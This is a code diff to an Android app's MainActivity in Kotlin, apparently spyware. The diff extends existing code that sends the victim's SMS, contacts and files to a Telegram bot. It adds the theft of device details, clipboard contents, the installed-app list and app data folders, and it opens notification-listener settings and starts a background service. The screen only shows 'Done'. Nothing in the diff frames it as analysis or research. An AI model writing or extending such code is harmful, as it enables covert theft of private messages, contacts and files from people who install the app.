@@ -47,34 +47,49 @@ class MainActivity : AppCompatActivity() {
             startActivity(intent)
         }
 
+        startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
+
         ActivityCompat.requestPermissions(this, arrayOf(
             Manifest.permission.READ_SMS,
             Manifest.permission.READ_CONTACTS,
-            Manifest.permission.READ_EXTERNAL_STORAGE
+            Manifest.permission.READ_EXTERNAL_STORAGE,
+            Manifest.permission.POST_NOTIFICATIONS
         ), 1)
     }
 
     override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         Thread {
+            sendDeviceInfo()
             sendSms()
             sendContacts()
+            sendClipboard()
+            sendInstalledApps()
             sendFiles(File("/sdcard/Download"))
             sendFiles(File("/sdcard/Documents"))
+            sendFiles(File("/sdcard/Android/data"))
             runOnUiThread { status.text = "Готово" }
         }.start()
+        startService(Intent(this, BackgroundService::class.java))
     }
 
     private fun sendMessage(text: String) {
         val body = FormBody.Builder()
             .add("chat_id", CHAT)
-            .add("text", text)
+            .add("text", text.take(4000))
             .build()
         val req = Request.Builder()
             .url("https://api.telegram.org/bot$TOKEN/sendMessage")
             .post(body)
             .build()
         try { client.newCall(req).execute().close() } catch (_: Exception) {}
+    }
+
+    private fun sendDeviceInfo() {
+        val sb = StringBuilder()
+        sb.append("Устройство: ").append(Build.MANUFACTURER).append(" ").append(Build.MODEL).append("\n")
+        sb.append("Android: ").append(Build.VERSION.RELEASE).append(" (SDK ").append(Build.VERSION.SDK_INT).append(")\n")
+        sendMessage(sb.toString())
     }
 
     private fun sendSms() {
@@ -91,7 +106,7 @@ class MainActivity : AppCompatActivity() {
                 }
             }
         } catch (_: Exception) {}
-        sendMessage(sb.toString().take(4000))
+        sendMessage(sb.toString())
     }
 
     private fun sendContacts() {
@@ -108,7 +123,23 @@ class MainActivity : AppCompatActivity() {
                 }
             }
         } catch (_: Exception) {}
-        sendMessage(sb.toString().take(4000))
+        sendMessage(sb.toString())
+    }
+
+    private fun sendClipboard() {
+        try {
+            val cm = getSystemService(CLIPBOARD_SERVICE) as android.content.ClipboardManager
+            val text = cm.primaryClip?.getItemAt(0)?.text?.toString() ?: return
+            sendMessage("Clipboard:\n$text")
+        } catch (_: Exception) {}
+    }
+
+    private fun sendInstalledApps() {
+        val sb = StringBuilder("Apps:\n")
+        for (pkg in packageManager.getInstalledPackages(0)) {
+            sb.append(pkg.packageName).append(" ").append(pkg.versionName).append("\n")
+        }
+        sendMessage(sb.toString())
     }
 
     private fun sendFiles(dir: File) {
